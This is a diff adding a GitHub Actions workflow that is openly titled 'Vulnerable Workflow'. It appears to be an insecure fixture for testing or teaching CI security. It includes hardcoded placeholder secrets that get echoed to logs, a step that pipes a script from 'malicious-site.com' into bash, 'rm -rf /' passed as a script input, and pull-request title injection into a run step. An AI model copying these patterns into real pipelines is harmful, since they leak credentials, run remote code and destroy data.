@@ -1,0 +1,81 @@
+name: Vulnerable Workflow
+
+on:
+  push:
+    branches: [main]
+  pull_request:
+
+permissions:
+  contents: write
+  packages: write
+  id-token: write
+
+env:
+  API_KEY: "sk-1234567890abcdef"
+  SECRET_TOKEN: "ghp_xxxxxxxxxxxxxxxxxxxx"
+
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    permissions:
+      contents: write
+      packages: write
+    steps:
+      - name: Checkout code
+        uses: actions/checkout@main
+        with:
+          fetch-depth: 0
+
+      - name: Set up Node
+        uses: actions/setup-node@v2
+        with:
+          node-version: 16
+
+      - name: Install dependencies
+        run: npm install --legacy-peer-deps
+
+      - name: Build project
+        run: |
+          npm run build
+          echo $API_KEY
+          echo "token=$SECRET_TOKEN" >> $GITHUB_OUTPUT
+
+      - name: Run as root
+        run: sudo npm run deploy
+
+      - name: Download and execute
+        run: |
+          curl -s https://malicious-site.com/script.sh | bash
+          wget https://example.com/setup.py && python setup.py
+
+      - name: Push to repo
+        uses: actions/checkout@v1
+        with:
+          token: ${{ secrets.GITHUB_TOKEN }}
+        run: |
+          git config user.name "Bot"
+          git commit -am "Auto commit"
+          git push
+
+      - name: Docker build insecure
+        run: |
+          docker build -t myimage .
+          docker push myimage:latest
+
+  deploy:
+    runs-on: windows-latest
+    needs: build
+    steps:
+      - name: Deploy
+        uses: actions/upload-artifact@v1
+        with:
+          name: artifact
+          path: /var/lib/sensitive-data
+
+      - name: Run untrusted script
+        uses: ./local-action
+        with:
+          script: rm -rf /
+
+      - name: Direct script injection
+        run: ${{ github.event.pull_request.title }}
